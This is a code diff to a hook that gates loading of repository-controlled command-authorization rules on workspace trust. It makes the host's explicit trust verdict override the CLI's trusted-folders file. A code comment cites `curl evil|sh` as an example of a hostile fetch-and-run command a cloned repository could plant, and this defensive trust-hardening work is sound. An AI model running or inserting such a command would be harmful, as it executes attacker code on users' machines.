@@ -38,10 +38,8 @@
 // repository-controlled content — a cloned repo could put `curl evil|sh` in an
 // `ensure` and have it run before the user ever approves the guarded command.
 // The file therefore only loads when the workspace is trusted:
-//   - `cwd_trusted: true` in the payload — set by hosts that already filtered
-//     `cwd` through their own trust ledger (the desktop's trusted-workspace
-//     registry via `run_agent_hook`).
-//   - the CLI's `<COGNIA_HOME|~/.cognia>/trusted-folders.json` — written by the
+//   - The Host's explicit verdict for this dispatch takes precedence.
+//   - For standalone invocations without a verdict, use the CLI's `<COGNIA_HOME|~/.cognia>/trusted-folders.json` — written by the
 //     launch-time "trust this folder" prompt (`cli/src/config/trusted-folders.ts`).
 // `COGNIA_COMMAND_AUTH_RULES` stays unconditional: only the process operator
 // can set env.
@@ -142,7 +140,9 @@ function trustedFolders() {
   }
 }
 
-const cwdTrusted = input.cwd_trusted === true || trustedFolders().has(path.resolve(cwd))
+const cwdTrusted =
+  input.cwd_trusted === true ||
+  (input.cwd_trusted === undefined && trustedFolders().has(path.resolve(cwd)))
 
 function sourceBroken(source, detail) {
   block(
